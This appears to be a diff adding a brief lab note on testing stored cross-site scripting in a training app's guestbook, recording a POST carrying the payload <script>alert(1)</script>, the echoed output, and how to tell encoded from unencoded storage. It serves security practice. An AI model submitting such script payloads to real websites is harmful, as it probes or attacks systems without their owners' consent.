@@ -1,0 +1,7 @@
+# Stored XSS: submit a script in the guestbook, then reload the page
+# level=low  2026-12-20 03:54:28 +0500
+$ POST /vulnerabilities/xss_s/  txtName=edvyro-test  mtxMessage=<script>alert(1)</script>
+
+edvyro-test
+<script>alert(1)</script>
+# (a <script> line = stored unencoded; &lt;script&gt; = encoded/safe)
